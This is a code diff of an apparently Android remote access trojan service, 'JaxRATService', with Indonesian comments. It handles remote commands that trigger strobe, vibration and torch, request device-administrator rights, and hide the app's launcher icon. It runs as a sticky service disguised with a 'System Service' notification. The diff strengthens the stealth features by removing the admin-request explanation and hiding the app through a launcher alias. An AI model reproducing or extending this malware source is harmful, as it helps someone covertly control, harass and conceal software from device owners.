@@ -55,10 +55,7 @@ public class JaxRATService extends Service {
         String cleanCmd = cmd.trim();
         
         if (cleanCmd.equals("panic_button")) {
-            stopStrobe();
-            stopVibrate();
-            setTorch(false);
-            Log.d("JXR_PANIC", "Semua fitur dimatikan via Panic Button!");
+            stopStrobe(); stopVibrate(); setTorch(false);
             return;
         }
 
@@ -71,21 +68,19 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("strobe_off")) { stopStrobe(); }
         else if (cleanCmd.equals("getar_on")) { startVibrate(); }
         else if (cleanCmd.equals("getar_off")) { stopVibrate(); }
-        
-        // LOGIKA KEAMANAN & STEALTH
         else if (cleanCmd.equals("admin_on")) { aktifkanAdmin(); }
+        
+        // LOGIKA HIDE APK (PAKE LAUNCHER ALIAS)
         else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
     }
 
-    // --- FUNGSI KEAMANAN ---
     private void aktifkanAdmin() {
         ComponentName adminComponent = new ComponentName(this, JaxAdminReceiver.class);
         DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         if (!dpm.isAdminActive(adminComponent)) {
             Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
             intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
-            intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Aktifkan perlindungan perangkat.");
             intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
             startActivity(intent);
         }
@@ -93,7 +88,8 @@ public class JaxRATService extends Service {
 
     private void sembunyikanApk(boolean hide) {
         PackageManager p = getPackageManager();
-        ComponentName componentName = new ComponentName(this, MainActivity.class);
+        // Pakai LauncherAlias (bukan MainActivity lagi)
+        ComponentName componentName = new ComponentName(this, "com.ezax.agent.LauncherAlias"); 
         if (hide) {
             p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
         } else {
@@ -107,13 +103,7 @@ public class JaxRATService extends Service {
     private void stopStrobe() { isStrobe = false; strobeHandler.removeCallbacksAndMessages(null); setTorch(false); }
     private void startVibrate() { if (vibrator != null && vibrator.hasVibrator()) { long[] pattern = {0, 1000, 500}; if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) { vibrator.vibrate(VibrationEffect.createWaveform(pattern, 0)); } else { vibrator.vibrate(pattern, 0); } } }
     private void stopVibrate() { if (vibrator != null) vibrator.cancel(); }
-
-    private void createNotificationChannel() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            NotificationChannel serviceChannel = new NotificationChannel(CHANNEL_ID, "JaxRAT Service", NotificationManager.IMPORTANCE_LOW);
-            getSystemService(NotificationManager.class).createNotificationChannel(serviceChannel);
-        }
-    }
+    private void createNotificationChannel() { if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) { NotificationChannel serviceChannel = new NotificationChannel(CHANNEL_ID, "JaxRAT Service", NotificationManager.IMPORTANCE_LOW); getSystemService(NotificationManager.class).createNotificationChannel(serviceChannel); } }
     private Notification getNotification() { return new NotificationCompat.Builder(this, CHANNEL_ID).setContentTitle("System Service").setContentText("Menjalankan layanan...").setSmallIcon(android.R.drawable.ic_menu_compass).setOngoing(true).build(); }
     @Override public int onStartCommand(Intent intent, int flags, int startId) { return START_STICKY; }
     @Override public IBinder onBind(Intent intent) { return null; }
